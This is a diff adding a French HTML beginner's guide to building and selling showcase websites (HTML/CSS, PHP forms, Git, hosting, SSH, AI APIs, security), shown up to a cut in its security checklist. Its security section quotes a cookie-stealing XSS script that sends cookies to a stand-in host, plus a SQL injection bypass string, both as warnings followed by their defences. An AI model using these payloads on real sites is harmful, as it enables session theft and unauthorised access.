@@ -1,0 +1,1256 @@
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Guide: Créer un Site Web Vitrine et le Vendre</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+        
+        :root {
+            --primary: #2563eb;
+            --danger: #dc2626;
+            --success: #16a34a;
+            --warning: #ca8a04;
+            --dark: #1e293b;
+            --light: #f8fafc;
+            --gray: #64748b;
+        }
+        
+        body {
+            font-family: 'Segoe UI', system-ui, sans-serif;
+            line-height: 1.7;
+            color: var(--dark);
+            background: var(--light);
+        }
+        
+        /* Header */
+        header {
+            background: linear-gradient(135deg, var(--dark) 0%, #334155 100%);
+            color: white;
+            padding: 60px 20px;
+            text-align: center;
+        }
+        
+        header h1 {
+            font-size: 2.5rem;
+            margin-bottom: 20px;
+        }
+        
+        .badge {
+            display: inline-block;
+            background: var(--danger);
+            color: white;
+            padding: 8px 16px;
+            border-radius: 4px;
+            font-weight: bold;
+            margin: 10px;
+        }
+        
+        /* Alert */
+        .alert {
+            background: #fef2f2;
+            border: 3px solid var(--danger);
+            border-left: none;
+            border-radius: 0 8px 8px 0;
+            padding: 20px;
+            margin: 20px;
+            border-left: 5px solid var(--danger);
+        }
+        
+        .alert-danger {
+            background: #fef2f2;
+            border-color: var(--danger);
+        }
+        
+        .alert-warning {
+            background: #fefce8;
+            border-color: var(--warning);
+        }
+        
+        .alert h3 {
+            color: var(--danger);
+            margin-bottom: 10px;
+        }
+        
+        /* Container */
+        .container {
+            max-width: 1000px;
+            margin: 0 auto;
+            padding: 40px 20px;
+        }
+        
+        /* Section */
+        section {
+            background: white;
+            padding: 40px;
+            margin: 30px 0;
+            border-radius: 12px;
+            box-shadow: 0 4px 6px -1px rgba(0,0,0,0.1);
+        }
+        
+        h2 {
+            color: var(--primary);
+            font-size: 1.8rem;
+            margin-bottom: 20px;
+            padding-bottom: 10px;
+            border-bottom: 3px solid var(--primary);
+        }
+        
+        h3 {
+            color: var(--dark);
+            font-size: 1.3rem;
+            margin: 25px 0 15px;
+        }
+        
+        /* Code blocks */
+        pre {
+            background: #1e293b;
+            color: #e2e8f0;
+            padding: 20px;
+            border-radius: 8px;
+            overflow-x: auto;
+            font-size: 0.9rem;
+            line-height: 1.5;
+        }
+        
+        code {
+            background: #f1f5f9;
+            padding: 2px 6px;
+            border-radius: 4px;
+            font-family: 'Consolas', monospace;
+            font-size: 0.9em;
+        }
+        
+        pre code {
+            background: transparent;
+            padding: 0;
+        }
+        
+        /* Tables */
+        table {
+            width: 100%;
+            border-collapse: collapse;
+            margin: 20px 0;
+        }
+        
+        th, td {
+            padding: 12px;
+            text-align: left;
+            border: 1px solid #e2e8f0;
+        }
+        
+        th {
+            background: var(--primary);
+            color: white;
+        }
+        
+        tr:nth-child(even) {
+            background: #f8fafc;
+        }
+        
+        /* Lists */
+        ul, ol {
+            margin: 15px 0;
+            padding-left: 25px;
+        }
+        
+        li {
+            margin: 10px 0;
+        }
+        
+        /* Checkbox custom */
+        .check-item {
+            display: flex;
+            align-items: flex-start;
+            gap: 10px;
+            margin: 15px 0;
+        }
+        
+        .check-item::before {
+            content: "✓";
+            color: var(--success);
+            font-weight: bold;
+            min-width: 20px;
+        }
+        
+        /* Warning block */
+        .warning-block {
+            background: #fef9c3;
+            border: 2px solid var(--warning);
+            border-radius: 8px;
+            padding: 20px;
+            margin: 20px 0;
+        }
+        
+        /* Info boxes */
+        .info-box {
+            background: #eff6ff;
+            border: 2px solid var(--primary);
+            border-radius: 8px;
+            padding: 20px;
+            margin: 20px 0;
+        }
+        
+        .success-box {
+            background: #f0fdf4;
+            border: 2px solid var(--success);
+            border-radius: 8px;
+            padding: 20px;
+            margin: 20px 0;
+        }
+        
+        /* Links */
+        a {
+            color: var(--primary);
+            text-decoration: underline;
+        }
+        
+        a:hover {
+            color: #1d4ed8;
+        }
+        
+        /* Footer */
+        footer {
+            background: var(--dark);
+            color: white;
+            padding: 40px 20px;
+            text-align: center;
+            margin-top: 40px;
+        }
+        
+        .contact-box {
+            background: #334155;
+            border-radius: 12px;
+            padding: 30px;
+            margin: 20px auto;
+            max-width: 600px;
+        }
+        
+        /* Responsive */
+        @media (max-width: 768px) {
+            header h1 {
+                font-size: 1.8rem;
+            }
+            
+            section {
+                padding: 20px;
+            }
+            
+            pre {
+                font-size: 0.8rem;
+            }
+        }
+        
+        /* TOC */
+        .toc {
+            background: #f1f5f9;
+            padding: 20px;
+            border-radius: 8px;
+            margin-bottom: 30px;
+        }
+        
+        .toc h3 {
+            margin-top: 0;
+        }
+        
+        .toc a {
+            display: block;
+            padding: 8px 0;
+            color: var(--dark);
+            text-decoration: none;
+        }
+        
+        .toc a:hover {
+            color: var(--primary);
+        }
+        
+        /* Buttons */
+        .btn {
+            display: inline-block;
+            background: var(--primary);
+            color: white;
+            padding: 12px 24px;
+            border-radius: 8px;
+            text-decoration: none;
+            font-weight: bold;
+            margin: 10px 5px;
+        }
+        
+        .btn:hover {
+            background: #1d4ed8;
+            color: white;
+        }
+        
+        .btn-danger {
+            background: var(--danger);
+        }
+        
+        .btn-danger:hover {
+            background: #b91c1c;
+        }
+    </style>
+</head>
+<body>
+    <header>
+        <h1>🛠️ Guide Complet</h1>
+        <h2 style="color:white;border:none;font-size:1.5rem">Créer un Site Web Vitrine et le Vendre</h2>
+        <span class="badge">🚨 LIRE IMPÉRATIF</span>
+        <p style="margin-top:20px;opacity:0.9">Pour les débutants qui veulent se lancer dans le développement web</p>
+    </header>
+    
+    <div class="container">
+        <!-- ALERTE SÉCURITÉ -->
+        <div class="alert alert-danger">
+            <h3>⚠️ ALERTE CRITIQUE - SÉCURITÉ !</h3>
+            <p>Si vous faites des <strong>erreurs de sécurité</strong> sur un site commercial :</p>
+            <ul style="margin-top:10px">
+                <li>❌ Vous pouvez avoir des <strong>PROCÈS</strong></li>
+                <li>❌ Vous pouvez avoir des <strong>AMENDES</strong> (jusqu'à 4 % du CA mondial !)</li>
+                <li>❌ Votre CLIENT peut avoir des problèmes avec la <strong>CNIL</strong></li>
+                <li>❌ Vous pouvez être <strong>responsable pénalement</strong></li>
+            </ul>
+            <p style="margin-top:15px;font-weight:bold;color:var(--danger)">SI TU AS UN DOUTE : CONTACTEZ-MOI !</p>
+        </div>
+        
+        <!-- TABLE DES MATIÈRES -->
+        <div class="toc">
+            <h3>📋 Table des Matières</h3>
+            <ol>
+                <li><a href="#quest-quoi">C'est quoi un site vitrine ?</a></li>
+                <li><a href="#html-css">Les bases : HTML/CSS (15 lignes + 3 lignes)</a></li>
+                <li><a href="#architecture">Architecture : Header/Footer/Contenu</a></li>
+                <li><a href="#backend-frontend">Backend vs Frontend</a></li>
+                <li><a href="#php">PHP : pourquoi on l'utilise</a></li>
+                <li><a href="#git">Git : le versionnement du code</a></li>
+                <li><a href="#hebergement">Hébergement : InfinityFree, Infomaniak, Netlify</a></li>
+                <li><a href="#ssh-ftp">SSH, FTP : comment mettre son site en ligne</a></li>
+                <li><a href="#ia">L'IA : quel outil utiliser et quand</a></li>
+                <li><a href="#securite">🚨 Sécurité : très important !</a></li>
+                <li><a href="#seo">SEO : comment être trouvé sur Google</a></li>
+                <li><a href="#prix">Prix et tarification</a></li>
+                <li><a href="#exemples">Exemples de sites faits</a></li>
+                <li><a href="#plus-loin">Pour aller plus loin</a></li>
+                <li><a href="#contact">Me contacter</a></li>
+            </ol>
+        </div>
+        
+        <!-- SECTION 1 -->
+        <section id="quest-quoi">
+            <h2>1. C'est quoi un site vitrine ? 🏪</h2>
+            <p>Un <strong>site vitrine</strong> c'est comme une carte de visite digitale. Il a pour but de :</p>
+            <ul>
+                <li>Présenter une entreprise, un artisan, un service</li>
+                <li>Permettre aux clients de contacter le professionnel</li>
+                <li>Montrer les services/produits proposés</li>
+                <li>Être trouvé sur Google (SEO)</li>
+            </ul>
+            <div class="info-box">
+                <strong>Ce n'est PAS un site e-commerce</strong> (pour vendre directement en ligne). Pour ça, il faut des choses plus compliquées (paiements, panier, etc.)
+            </div>
+            <h3>Exemples concrets :</h3>
+            <ul>
+                <li>Site pour un plombier : "Voici mes services, mes tarifs, mes photos de réalisations, comment me contacter"</li>
+                <li>Site pour un photographe : "Mon portfolio, mes prix, formulaire de contact"</li>
+                <li>Site pour un restaurant : "Menu, photos des plats, horaires, réservation"</li>
+            </ul>
+            <p style="margin-top:15px;font-weight:bold;color:var(--success)">Objectif : Convertir les visiteurs en clients ! 🎯</p>
+        </section>
+        
+        <!-- SECTION 2 -->
+        <section id="html-css">
+            <h2>2. Les bases : HTML/CSS 📝</h2>
+            
+            <h3>2.1 HTML : La Structure</h3>
+            <p><strong>HTML</strong> = HyperText Markup Language. C'est le squelette de votre page.</p>
+            <pre><code>&lt;!DOCTYPE html&gt;
+&lt;html lang="fr"&gt;
+&lt;head&gt;
+    &lt;meta charset="UTF-8"&gt;
+    &lt;title&gt;Mon Super Site&lt;/title&gt;
+    &lt;link rel="stylesheet" href="style.css"&gt;
+&lt;/head&gt;
+&lt;body&gt;
+    &lt;!-- Header = En-tête --&gt;
+    &lt;header&gt;
+        &lt;h1&gt;Mon Entreprise&lt;/h1&gt;
+        &lt;nav&gt;
+            &lt;a href="#accueil"&gt;Accueil&lt;/a&gt;
+            &lt;a href="#services"&gt;Services&lt;/a&gt;
+            &lt;a href="#contact"&gt;Contact&lt;/a&gt;
+        &lt;/nav&gt;
+    &lt;/header&gt;
+
+    &lt;!-- Contenu principal --&gt;
+    &lt;main&gt;
+        &lt;section id="accueil"&gt;
+            &lt;h2&gt;Bienvenue!&lt;/h2&gt;
+            &lt;p&gt;Voici ma super entreprise...&lt;/p&gt;
+        &lt;/section&gt;
+        
+        &lt;section id="services"&gt;
+            &lt;h2&gt;Mes Services&lt;/h2&gt;
+            &lt;p&gt;Service 1, Service 2, Service 3&lt;/p&gt;
+        &lt;/section&gt;
+        
+        &lt;section id="contact"&gt;
+            &lt;h2&gt;Me Contacter&lt;/h2&gt;
+            &lt;p&gt;Email: mon@email.fr&lt;/p&gt;
+        &lt;/section&gt;
+    &lt;/main&gt;
+
+    &lt;!-- Footer = Pied de page --&gt;
+    &lt;footer&gt;
+        &lt;p&gt;© 2024 Mon Entreprise - Créé avec ❤️&lt;/p&gt;
+    &lt;/footer&gt;
+&lt;/body&gt;
+&lt;/html&gt;</code></pre>
+            
+            <h3>Explications rapides :</h3>
+            <ul>
+                <li><code>&lt;header&gt;</code> = L'en-tête (logo, menu)</li>
+                <li><code>&lt;main&gt;</code> = Le contenu principal</li>
+                <li><code>&lt;footer&gt;</code> = Le pied de page</li>
+                <li><code>&lt;nav&gt;</code> = La navigation</li>
+                <li><code>&lt;section&gt;</code> = Une section de contenu</li>
+                <li><code>&lt;h1&gt;</code>, <code>&lt;h2&gt;</code> = Les titres</li>
+                <li><code>&lt;p&gt;</code> = Un paragraphe</li>
+                <li><code>&lt;a&gt;</code> = Un lien</li>
+            </ul>
+            
+            <h3>2.2 CSS : Le Style (3 lignes pour commencer !)</h3>
+            <pre><code>/* style.css - 3 lignes pour commencer */
+body {
+    font-family: Arial, sans-serif;
+    margin: 0;
+    padding: 0;
+}
+
+header {
+    background: #2c3e50;
+    color: white;
+    padding: 20px;
+}
+
+nav a {
+    color: white;
+    margin-right: 15px;
+    text-decoration: none;
+}
+
+section {
+    padding: 40px 20px;
+}
+
+footer {
+    background: #34495e;
+    color: white;
+    padding: 20px;
+    text-align: center;
+}</code></pre>
+            
+            <div class="success-box">
+                <strong>C'est tout simple :</strong>
+                <ul>
+                    <li><code>background</code> = couleur de fond</li>
+                    <li><code>color</code> = couleur du texte</li>
+                    <li><code>padding</code> = espace INTÉRIEUR</li>
+                    <li><code>margin</code> = espace EXTÉRIEUR</li>
+                    <li><code>text-decoration: none</code> = pas de soulignement</li>
+                </ul>
+            </div>
+        </section>
+        
+        <!-- SECTION 3 -->
+        <section id="architecture">
+            <h2>3. Architecture d'un site 🏗️</h2>
+            
+            <h3>3.1 HEADER (En-tête)</h3>
+            <p>Le header c'est la <strong> PREMIÈRE CHOSE </strong> que les gens voient. Il contient :</p>
+            <ul>
+                <li>Le logo ou le nom de l'entreprise</li>
+                <li>Le menu de navigation</li>
+                <li>Eventuellement un bouton d'appel à l'action</li>
+            </ul>
+            
+            <h3>3.2 FOOTER (Pied de page)</h3>
+            <p>Le footer c'est la <strong> DERNIÈRE CHOSE </strong>. Obligatoirement :</p>
+            <ul>
+                <li>Copyright © 2024 [Nom]</li>
+                <li><strong>Mentions légales</strong> (obligatoire !)</li>
+                <li>Politique de confidentialité (si collecte de données)</li>
+                <li>Liens vers les réseaux sociaux</li>
+            </ul>
+            
+            <h3>3.3 CONTENU PRINCIPAL (Main)</h3>
+            <p>C'est là où vous mettez :</p>
+            <ul>
+                <li>La présentation</li>
+                <li>Les services</li>
+                <li>Le portfolio/les réalisations</li>
+                <li>Les témoignages clients</li>
+                <li>Le formulaire de contact</li>
+            </ul>
+            
+            <div class="warning-block">
+                <strong>⚠️ IMPORTANT :</strong> Chaque page a <strong>UN SEUL H1</strong> (titre principal) ! Google n'aime pas les sites avec plusieurs H1.
+            </div>
+        </section>
+        
+        <!-- SECTION 4 -->
+        <section id="backend-frontend">
+            <h2>4. Backend vs Frontend ⚙️</h2>
+            
+            <h3>4.1 FRONTEND (Ce qu'on VOIT)</h3>
+            <p>Le frontend c'est la partie <strong>VISIBLE</strong> du site :</p>
+            <ul>
+                <li>HTML (structure)</li>
+                <li>CSS (style)</li>
+                <li>JavaScript (interactivité)</li>
+                <li>Images, vidéos</li>
+            </ul>
+            <p><em>C'est comme la façade d'un magasin</em></p>
+            
+            <h3>4.2 BACKEND (Ce qu'on NE VOIT PAS)</h3>
+            <p>Le backend c'est la partie <strong>INVISIBLE</strong> mais indispensable :</p>
+            <ul>
+                <li>Serveur (où le site est hébergé)</li>
+                <li>Base de données</li>
+                <li><strong>PHP</strong> (le langage qui traite les données)</li>
+                <li>API (les ponts entre les systèmes)</li>
+            </ul>
+            <p><em>C'est comme l'arrière-boutique</em></p>
+            
+            <h3>4.3 Exemple concret :</h3>
+            <p>Tu vas sur un site et tu remplis un formulaire de contact :</p>
+            <ol>
+                <li><strong>Frontend :</strong> Tu vois le formulaire, tu entres ton nom, email, message</li>
+                <li><strong>Backend :</strong> PHP traite le formulaire</li>
+                <li><strong>Backend :</strong> Le serveur envoie un email au professionnel</li>
+                <li><strong>Frontend :</strong> Tu vois "Merci pour votre message !"</li>
+            </ol>
+        </section>
+        
+        <!-- SECTION 5 -->
+        <section id="php">
+            <h2>5. PHP : pourquoi on l'utilise 🐘</h2>
+            
+            <h3>5.1 C'est quoi PHP ?</h3>
+            <p><strong>PHP</strong> = "PHP: Hypertext Preprocessor". C'est un langage qui <strong>tourne sur le serveur</strong> (pas dans le navigateur).</p>
+            
+            <h3>Avantages :</h3>
+            <ul>
+                <li>✅ Gratuit et open source</li>
+                <li>✅ Fonctionne超级 bien avec les bases de données</li>
+                <li>✅ Facile à apprendre</li>
+                <li>✅ Presque TOUS les hébergeurs le supportent</li>
+                <li>✅ Parfait pour les sites vitrines</li>
+            </ul>
+            
+            <h3>Inconvénients :</h3>
+            <ul>
+                <li>❌ Le code source est visible sur le serveur (attention aux secrets !)</li>
+                <li>❌ Pas le plus performant pour les très gros sites</li>
+                <li>❌ Peut être vulnérable si mal codé</li>
+            </ul>
+            
+            <h3>5.2 Exemple PHP : Formulaire de contact</h3>
+            <pre><code>&lt;?php
+// Vérifier si le formulaire est soumis
+if ($_SERVER["REQUEST_METHOD"] == "POST") {
+    // Récupérer les données
+    $nom = htmlspecialchars($_POST["nom"]);
+    $email = htmlspecialchars($_POST["email"]);
+    $message = htmlspecialchars($_POST["message"]);
+    
+    // Valider l'email
+    if (filter_var($email, FILTER_VALIDATE_EMAIL)) {
+        echo "Merci $nom! Votre message a été envoyé.";
+    } else {
+        echo "Erreur: Email invalide.";
+    }
+}
+?&gt;
+
+&lt;!-- Formulaire HTML --&gt;
+&lt;form method="POST" action="contact.php"&gt;
+    &lt;input type="text" name="nom" placeholder="Votre nom" required&gt;
+    &lt;input type="email" name="email" placeholder="Votre email" required&gt;
+    &lt;textarea name="message" placeholder="Votre message" required&gt;&lt;/textarea&gt;
+    &lt;button type="submit"&gt;Envoyer&lt;/button&gt;
+&lt;/form&gt;</code></pre>
+            
+            <div class="alert alert-danger">
+                <h3>🚨 TRES IMPORTANT - La sécurité :</h3>
+                <ul>
+                    <li><code>htmlspecialchars()</code> = Empêche les attaques XSS</li>
+                    <li><code>filter_var()</code> = Vérifie que l'email est valide</li>
+                    <li><strong>NE JAMAIS</strong> faire confiance aux données utilisateur directement !</li>
+                </ul>
+            </div>
+        </section>
+        
+        <!-- SECTION 6 -->
+        <section id="git">
+            <h2>6. Git : le versionnement du code 📦</h2>
+            
+            <h3>6.1 C'est quoi Git ?</h3>
+            <p><strong>Git</strong> c'est un système qui :</p>
+            <ul>
+                <li>Sauvegarde chaque modification de votre code</li>
+                <li>Permet de revenir en arrière si besoin</li>
+                <li>Permet de travailler à plusieurs</li>
+                <li>Est <strong>LA NORME</strong> dans l'industrie</li>
+            </ul>
+            
+            <div class="warning-block">
+                <strong>Sans Git, tu n'es PAS un développeur professionnel !</strong>
+            </div>
+            
+            <h3>6.2 Les commandes essentielles :</h3>
+            <pre><code># INITIALISER un nouveau projet
+git init
+
+# AJOUTER tous les fichiers
+git add .
+
+# FAIRE un "snapshot" (commit)
+git commit -m "Mon premier commit"
+
+# VOIR le statut
+git status
+
+# VOIR l'historique
+git log
+
+# CRÉER une branche
+git branch ma-branche
+
+# CHANGER de branche
+git checkout ma-branche
+
+# FUSIONNER des branches
+git merge ma-branche</code></pre>
+            
+            <h3>6.3 Créer un repo GitHub :</h3>
+            <ol>
+                <li>Va sur <strong>github.com</strong></li>
+                <li>Clique <strong>"New repository"</strong></li>
+                <li>Donne un nom (ex: "mon-site-vitrine")</li>
+                <li>Choisis <strong>Public</strong> ou <strong>Private</strong></li>
+                <li>Clique <strong>"Create repository"</strong></li>
+                <li>Suis les instructions pour pousser ton code</li>
+            </ol>
+            
+            <h3>6.4 POURQUOI c'est important :</h3>
+            <ul>
+                <li><strong>Sécurité :</strong> Si tu casses ton site, tu peux revenir en arrière</li>
+                <li><strong>Professionnalisme :</strong> Les clients adorent voir que vous utilisez Git</li>
+                <li><strong>Travail d'équipe :</strong> Si vous bossez à plusieurs</li>
+                <li><strong>Portfolio :</strong> Vous pouvez montrer votre code !</li>
+            </ul>
+        </section>
+        
+        <!-- SECTION 7 -->
+        <section id="hebergement">
+            <h2>7. Hébergement : InfinityFree, Infomaniak, Netlify 🌐</h2>
+            
+            <h3>7.1 Tableau comparatif :</h3>
+            <table>
+                <tr>
+                    <th>Hébergeur</th>
+                    <th>Prix</th>
+                    <th>PHP</th>
+                    <th>MySQL</th>
+                    <th>Domaine</th>
+                </tr>
+                <tr>
+                    <td><strong>InfinityFree</strong></td>
+                    <td>Gratuit ✅</td>
+                    <td>✅</td>
+                    <td>✅</td>
+                    <td>.epizy.com</td>
+                </tr>
+                <tr>
+                    <td><strong>Infomaniak</strong></td>
+                    <td>~5€/mois</td>
+                    <td>✅</td>
+                    <td>✅</td>
+                    <td>.infomaniak.com</td>
+                </tr>
+                <tr>
+                    <td><strong>Netlify</strong></td>
+                    <td>Gratuit ✅</td>
+                    <td>❌</td>
+                    <td>❌</td>
+                    <td>.netlify.app</td>
+                </tr>
+                <tr>
+                    <td><strong>OVH</strong></td>
+                    <td>~5€/mois</td>
+                    <td>✅</td>
+                    <td>✅</td>
+                    <td>❌</td>
+                </tr>
+            </table>
+            
+            <h3>7.2 InfinityFree (Recommandé pour DÉBUTER)</h3>
+            <ul>
+                <li>✅ 100% Gratuit</li>
+                <li>✅ PHP + MySQL</li>
+                <li>✅ Nom de domaine gratuit</li>
+                <li>❌ Serveurs parfois lents</li>
+                <li>❌ Pas de SSL automatique</li>
+            </ul>
+            
+            <h3>7.3 Infomaniak (Pour PROJETS SÉRIEUX)</h3>
+            <ul>
+                <li>✅ Serveurs très rapides (Suisse)</li>
+                <li>✅ Support excellent</li>
+                <li>✅ SSL gratuit</li>
+                <li>✅ <strong>RGPD compliant</strong></li>
+                <li>❌ Payant (~5€/mois)</li>
+            </ul>
+            
+            <h3>7.4 Netlify (Pour sites STATIQUES)</h3>
+            <ul>
+                <li>✅ 100% Gratuit</li>
+                <li>✅ Déploiement automatique</li>
+                <li>✅ SSL gratuit</li>
+                <li>❌ <strong>PAS DE PHP !</strong></li>
+            </ul>
+            
+            <div class="alert alert-danger">
+                <strong>⚠️ Attention :</strong> Netlify = seulement HTML/CSS/JS. <strong>Pas de PHP !</strong> Donc pas de formulaire dynamique.
+            </div>
+            
+            <h3>Mon conseil :</h3>
+            <table>
+                <tr>
+                    <th>Ton niveau</th>
+                    <th>Hébergeur recommandé</th>
+                </tr>
+                <tr>
+                    <td>Débutant complet</td>
+                    <td><strong>InfinityFree</strong></td>
+                </tr>
+                <tr>
+                    <td>Projet sérieux/client</td>
+                    <td><strong>Infomaniak</strong></td>
+                </tr>
+                <tr>
+                    <td>Site statique (HTML only)</td>
+                    <td><strong>Netlify</strong></td>
+                </tr>
+            </table>
+        </section>
+        
+        <!-- SECTION 8 -->
+        <section id="ssh-ftp">
+            <h2>8. SSH, FTP : comment mettre son site en ligne 📤</h2>
+            
+            <h3>8.1 FTP (File Transfer Protocol)</h3>
+            <p>C'est la <strong>méthode la plus simple</strong> pour les débutants :</p>
+            
+            <h4>Avec FileZilla :</h4>
+            <ol>
+                <li>Télécharge <strong>FileZilla</strong> (gratuit)</li>
+                <li>Ouvre le software</li>
+                <li>Entre les identifiants :
+                    <ul>
+                        <li>Hôte : ftp.monsite.com</li>
+                        <li>Identifiant : ton-email</li>
+                        <li>Mot de passe : ton-mdp</li>
+                        <li>Port : 21</li>
+                    </ul>
+                </li>
+                <li>Glisse-dépose tes fichiers dans <code>/htdocs</code> ou <code>/public_html</code></li>
+            </ol>
+            
+            <h3>8.2 SSH (Secure Shell)</h3>
+            <p>Pour se connecter <strong>directement</strong> au serveur :</p>
+            <pre><code># Se connecter
+ssh utilisateur@serveur.com
+
+# Naviguer dans les dossiers
+cd /var/www/html
+ls -la
+
+# Voir les erreurs PHP
+tail -f /var/log/apache2/error.log
+
+# Mettre à jour le site
+git pull origin main</code></pre>
+            
+            <div class="alert alert-danger">
+                <h3>🚨 SÉCURITÉ :</h3>
+                <ul>
+                    <li><strong>NE JAMAIS</strong> donner ton mot de passe SSH !</li>
+                    <li>Utilise des clés SSH (plus sûr)</li>
+                    <li>Si tu dois donner un accès : crée un utilisateur spécial</li>
+                </ul>
+            </div>
+        </section>
+        
+        <!-- SECTION 9 -->
+        <section id="ia">
+            <h2>9. L'IA : quel outil utiliser et quand 🤖</h2>
+            
+            <h3>9.1 Tableau comparatif :</h3>
+            <table>
+                <tr>
+                    <th>IA</th>
+                    <th>Usage principal</th>
+                    <th>Prix</th>
+                    <th>RGPD</th>
+                    <th>Français</th>
+                </tr>
+                <tr>
+                    <td><strong>ChatGPT</strong></td>
+                    <td>Tout faire</td>
+                    <td>Freemium</td>
+                    <td>❌ US</td>
+                    <td>✅</td>
+                </tr>
+                <tr>
+                    <td><strong>Gemini</strong></td>
+                    <td>Recherche + Code</td>
+                    <td>Gratuit</td>
+                    <td>❌ US</td>
+                    <td>✅</td>
+                </tr>
+                <tr>
+                    <td><strong>Mistral</strong></td>
+                    <td>Code + Français</td>
+                    <td>Gratuit</td>
+                    <td>✅ FR</td>
+                    <td>✅</td>
+                </tr>
+                <tr>
+                    <td><strong>Claude</strong></td>
+                    <td>Code + Analyse</td>
+                    <td>Freemium</td>
+                    <td>❌ US</td>
+                    <td>✅</td>
+                </tr>
+            </table>
+            
+            <h3>9.2 Quand utiliser QUOI :</h3>
+            <ul>
+                <li><strong>Pour coder :</strong> ✅ Mistral (RGPD, gratuit) ou ChatGPT</li>
+                <li><strong>Pour rédiger du texte :</strong> ✅ ChatGPT ou Mistral</li>
+                <li><strong>Pour créer des idées :</strong> ✅ Tous</li>
+            </ul>
+            
+            <h3>9.3 Comment UTILISER l'IA CORRECTEMENT :</h3>
+            
+            <div class="warning-block">
+                <h4>❌ MAUVAIS EXEMPLE :</h4>
+                <p>"Créer un site web" → L'IA ne sait pas ce que tu veux. Résultat : code nul.</p>
+            </div>
+            
+            <div class="success-box">
+                <h4>✅ BON EXEMPLE :</h4>
+                <p>"Je veux créer un site vitrine pour un plombier.<br>
+                Il doit avoir :<br>
+                - Une page d'accueil avec présentation<br>
+                - Une page services (dépannage, installation)<br>
+                - Une page contact avec formulaire PHP<br>
+                - Design professionnel, couleurs bleu/blanc<br>
+                - Code en PHP avec structure MVC svp"</p>
+            </div>
+            
+            <p style="font-weight:bold;color:var(--success)">Plus tu es PRÉCIS, meilleur est le résultat !</p>
+            
+            <h3>9.4 Intégrer l'IA dans ton site (via API Mistral)</h3>
+            <pre><code>&lt;?php
+// Mistral API - Données en France (RGPD!)
+
+// 1. Obtenir une clé API sur mistral.ai
+$api_key = "ton_api_key_mistral";
+
+// 2. Préparer la requête
+$ch = curl_init('https://api.mistral.ai/v1/chat/completions');
+curl_setopt($ch, CURLOPT_RETURNTRANSFER, true);
+curl_setopt($ch, CURLOPT_POSTFIELDS, json_encode([
+    'model' => 'mistral-small-latest',
+    'messages' => [
+        ['role' => 'user', 'content' => 'Explique-moi comment réparer un robinets']
+    ]
+]));
+curl_setopt($ch, CURLOPT_HTTPHEADER, [
+    'Authorization: Bearer ' . $api_key,
+    'Content-Type: application/json'
+]);
+
+// 3. Récupérer la réponse
+$response = curl_exec($ch);
+$data = json_decode($response, true);
+echo $data['choices'][0]['message']['content'];
+?&gt;</code></pre>
+            
+            <div class="alert alert-danger">
+                <strong>⚠️ SÉCURITÉ :</strong>
+                <ul>
+                    <li>NE JAMAIS exposer ta clé API publiquement !</li>
+                    <li>Utilise des variables d'environnement</li>
+                    <li>Pour un site commercial : utilise <strong>Mistral</strong> (données en France)</li>
+                </ul>
+            </div>
+            
+            <h3>9.5 Comment rester À JOUR :</h3>
+            <p><strong>Abonnez-vous à :</strong></p>
+            <ul>
+                <li>📺 <strong>TikTok</strong> : @devtheory, @coding_ads</li>
+                <li>📺 <strong>YouTube</strong> : Grafikart, Les Teachers du Net</li>
+                <li>📱 <strong>LinkedIn</strong> : Suivez des devs pédagogues</li>
+                <li>📧 <strong>Newsletters</strong> : Dev.to, CSS-Tricks</li>
+            </ul>
+        </section>
+        
+        <!-- SECTION 10 - SÉCURITÉ -->
+        <section id="securite" style="border: 4px solid var(--danger);">
+            <h2 style="color:var(--danger)">10. 🚨 SÉCURITÉ : TRÈS IMPORTANT 🚨 🛡️</h2>
+            
+            <div class="alert alert-danger" style="margin:0">
+                <h3>⚠️ ALERTE CRITIQUE !</h3>
+                <p>Si vous faites des <strong>erreurs de sécurité</strong> sur un site commercial :</p>
+                <ul>
+                    <li>❌ Vous pouvez avoir des <strong>PROCÈS</strong></li>
+                    <li>❌ Vous pouvez avoir des <strong>AMENDES</strong> (jusqu'à 4 % du CA mondial !)</li>
+                    <li>❌ Votre CLIENT peut avoir des problèmes avec la <strong>CNIL</strong></li>
+                    <li>❌ Vous pouvez être <strong>responsable pénalement</strong></li>
+                </ul>
+                <p style="font-weight:bold;margin-top:15px;font-size:1.2em;color:var(--danger)">SI TU AS UN DOUTE : CONTACTEZ-MOI !</p>
+            </div>
+            
+            <h3>10.1 Les PRINCIPAUX RISQUES :</h3>
+            
+            <h4>🔴 XSS (Cross-Site Scripting)</h4>
+            <p>C'est quand un pirate injecte du JavaScript malveillant :</p>
+            <pre><code>&lt;script&gt;document.location='https://pirate.com?cookie='+document.cookie&lt;/script&gt;
+
+&lt;!-- Ce script vole les cookies des visiteurs ! --&gt;</code></pre>
+            <p><strong>COMMENT SE PROTÉGER :</strong></p>
+            <pre><code>// TOUJOURS utiliser htmlspecialchars()
+echo htmlspecialchars($donnee_utilisateur, ENT_QUOTES, 'UTF-8');</code></pre>
+            
+            <h4>🔴 Injection SQL</h4>
+            <p>C'est quand un pirate injecte du SQL pour voler ta base :</p>
+            <pre><code>' OR '1'='1  -- Ceci contourne l'authentification!</code></pre>
+            <p><strong>COMMENT SE PROTÉGER :</strong></p>
+            <pre><code>// Utiliser des REQUÊTES PARAMÉTRISÉES
+$stmt = $pdo->prepare("SELECT * FROM users WHERE email = :email");
+$stmt->execute(['email' => $email]);
+$user = $stmt->fetch();</code></pre>
+            
+            <h4>🔴 Mots de passe FAIBLES</h4>
+            <p>"123456", "password", "admin" = piratés en 1 seconde !</p>
+            <p><strong>COMMENT SE PROTÉGER :</strong></p>
+            <pre><code>// Hasher un mot de passe
+$hash = password_hash($mot_de_passe, PASSWORD_DEFAULT);
+
+// Vérifier un mot de passe
+if (password_verify($mot_de_passe, $hash)) {
+    // Connexion réussie !
+}</code></pre>
+            
+            <h3>10.2 Checklist sécurité OBLIGATOIRE :</h3>
+            <table>
+                <tr>
+                    <th>Action</th>
+                    <th>Priorité</th>
+                </tr>
+                <tr>
+                    <td>Utiliser HTTPS (SSL)</td>
+                    <td style="color:var(--danger)">🚨 CRITICAL</td>
+                </tr>
+                <tr>
+                    <td>htmlspecialchars() sur toutes les données</td>
+                    <td style="color:var(--danger)">🚨 CRITICAL</td>
+                </tr>
+                <tr>
+                    <td>Requêtes paramétrisées (PDO)</td>
+                    <td style="color:var(--danger)">🚨 CRITICAL</td>
+                </tr>
+                <tr>
+                    <td>Mots de passe hashés</td>
+                    <td style="color:var(--danger)">🚨 CRITICAL</td>
+                </tr>
